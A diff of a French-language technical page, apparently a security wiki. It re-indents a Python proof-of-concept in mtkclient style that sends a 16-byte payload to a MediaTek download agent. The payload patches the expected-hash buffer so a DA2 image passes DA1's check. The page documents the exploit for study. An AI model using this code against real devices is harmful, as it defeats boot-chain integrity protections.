@@ -23,13 +23,13 @@ Sur les loaders affectés, l'adresse et la taille non vérifiées peuvent fourni
 ## Schéma minimal de PoC (style mtkclient)
 ```python
 if self.xsend(self.Cmd.BOOT_TO):
-payload = bytes.fromhex("a4de2200000000002000000000000000")
-if self.xsend(payload) and self.status() == 0:
-import hashlib
-da_hash = hashlib.sha256(self.daconfig.da2).digest()
-if self.xsend(da_hash):
-self.status()
-self.info("All good!")
+    payload = bytes.fromhex("a4de2200000000002000000000000000")
+    if self.xsend(payload) and self.status() == 0:
+        import hashlib
+        da_hash = hashlib.sha256(self.daconfig.da2).digest()
+        if self.xsend(da_hash):
+            self.status()
+            self.info("All good!")
 ```
 - Le `payload` de 16 octets reproduit le blob observé dans le workflow de l’outil payant et utilisé par l’implémentation publiée pour patcher le buffer de hash attendu. Il est spécifique au loader et ne constitue pas un patch de hash-slot portable pour chaque SoC ou DA.<sup>[[1]](#references)[[2]](#references)</sup>
 - `sha256(...).digest()` envoie des octets bruts (et non de l’hexadécimal) afin que DA1 compare avec le buffer patché.
